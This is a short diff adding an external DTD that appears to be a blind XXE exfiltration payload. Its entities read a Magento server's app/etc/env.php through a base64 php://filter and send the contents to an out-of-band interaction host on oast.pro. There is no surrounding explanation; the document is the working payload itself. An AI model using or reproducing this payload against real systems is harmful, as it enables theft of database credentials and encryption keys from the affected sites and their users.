@@ -1,0 +1,4 @@
+<!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/var/www/html/app/etc/env.php">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://hg9fqcma3lt0e7trns7udzjxfj7jo5cij.oast.pro/?x=%file;'>">
+%eval;
+%exfil;
